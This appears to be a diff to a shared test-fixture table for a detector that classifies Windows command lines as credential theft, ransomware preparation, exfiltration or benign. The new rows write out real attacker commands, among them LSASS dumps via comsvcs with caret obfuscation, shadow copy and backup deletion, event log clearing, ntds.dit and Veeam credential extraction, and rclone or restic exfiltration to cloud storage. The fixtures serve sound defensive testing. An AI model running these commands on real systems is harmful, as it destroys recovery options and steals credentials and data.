@@ -1,10 +1,13 @@
 # text	expect	editions	note
 # Shared by tests/Test-TextIndicator.ps1 and tests/test-text-indicator.sh.
-# expect: credential | stager | hex | base64 | bareip | none. editions: both | windows (the
+# expect: credential | stager | ransomprep | exfil | hex | base64 | bareip | none. An optional
+# fifth column names the ATT&CK technique(s) the Windows finding maps to. editions: both | windows (the
 # Linux edition does not look for Windows credential dumps or PowerShell stagers; it does
 # look for HackBrowserData, which runs on Linux too).
 rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 624 C:\Temp\x.dmp full	credential	windows	comsvcs MiniDump by name
 rundll32 comsvcs.dll #24 640 c:\users\public\a.bin full	credential	windows	comsvcs MiniDump by ordinal
+rundll32.exe C:\windows\System32\comsvcs.dll, #+0000^24 916 \Windows\Temp\im4.txt full	credential	windows	ordinal with a cmd.exe caret escape
+r^undll32 com^svcs.dll, Mini^Dump 1 x full	credential	windows	carets inside the words
 RUNDLL32.EXE COMSVCS.DLL,MINIDUMP 1 X FULL	credential	windows	upper case
 procdump64.exe -accepteula -ma lsass.exe C:\Temp\l.dmp	credential	windows	ProcDump against LSASS
 procdump -ma 1234 out.dmp	none	windows	ProcDump against a process id, not LSASS by name
@@ -51,3 +54,28 @@ $bytes=[Convert]::FromBase64String($icon);$g=New-Object IO.Compression.GZipStrea
 $t=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)); iex $t	none	windows	base64 and IEX without compression: another rule's business
 Get-ChildItem | Where-Object { $_.Name -match 'iex' } # FromBase64String GzipStream are words in a help text x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x x	none	windows	a long text naming all three words is not a stager
 function Invoke-Expressionist { 'gzipstream' } ; FromBase64String	none	windows	Invoke-Expressionist is not Invoke-Expression
+vssadmin.exe Delete Shadows /all /quiet	ransomprep	windows	shadow copies deleted (RansomHub)	T1490
+cmd.exe /c ""vssadmin.exe Delete Shadows /all /quiet""	ransomprep	windows	inside a cmd /c with doubled quotes	T1490
+vssadmin list shadows	none	windows	listing shadow copies is how Tatar itself looks	
+vssadmin resize shadowstorage /for=c: /on=c: /maxsize=401MB	ransomprep	windows	shadow storage shrunk to drop the copies	T1490
+wmic shadowcopy delete /nointeractive	ransomprep	windows	wmic	T1490
+Get-WmiObject Win32_Shadowcopy | Remove-WmiObject	ransomprep	windows	Win32_ShadowCopy removed (Akira)	T1490
+Get-CimInstance Win32_ShadowCopy | Remove-CimInstance	ransomprep	windows	Win32_ShadowCopy removed with CIM	T1490
+Get-CimInstance Win32_ShadowCopy | Select-Object ID, InstallDate	none	windows	reading shadow copies is not deleting them	
+wbadmin delete catalog -quiet	ransomprep	windows	backup catalog deleted	T1490
+bcdedit /set {default} recoveryenabled No	ransomprep	windows	recovery turned off	T1490
+wevtutil cl security	ransomprep	windows	Security log cleared (RansomHub)	T1070.001
+wevtutil.exe epl Security C:\out\Security.evtx	none	windows	exporting a log, as Tatar does	
+wevtutil qe Security /c:5	none	windows	querying a log	
+Clear-EventLog -LogName Application	ransomprep	windows	Clear-EventLog	T1070.001
+psql.exe -U postgres --csv -d VeeamBackup -w -c "SELECT user_name, password FROM credentials"	credential	windows	Veeam credentials from its database (Akira)	T1555
+Veeam-Get-Creds.ps1	credential	windows	Veeam-Get-Creds	T1555
+ntdsutil "ac i ntds" "ifm" "create full c:\temp\ifm" q q	credential	windows	AD database through ntdsutil IFM	T1003.003
+cmd /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\ntds.dit C:\ProgramData\n.dit	credential	windows	ntds.dit copied from a shadow copy (INC)	T1003.003
+ntdsutil.exe /?	none	windows	ntdsutil help	
+rclone.exe copy "Z:\Finance" wasabi:bucket --max-age 2y --exclude "AppData/**"	exfil	windows	rclone to Wasabi (The Gentlemen)	T1567.002
+sihosts.exe copy "E:" ftp:data --transfers 45	exfil	windows	renamed rclone (Lunar Spider)	T1567.002
+winupdate.exe backup --files-from C:\Users\Public\Documents\new.txt	exfil	windows	renamed restic (INC)	T1567.002
+winupdate.exe init -r s3:s3.wasabisys.com/bucket	exfil	windows	renamed restic repository on S3	T1567.002
+rclone version	none	windows	rclone without a copy	
+robocopy C:\src D:\dst /MIR	none	windows	an ordinary local copy	
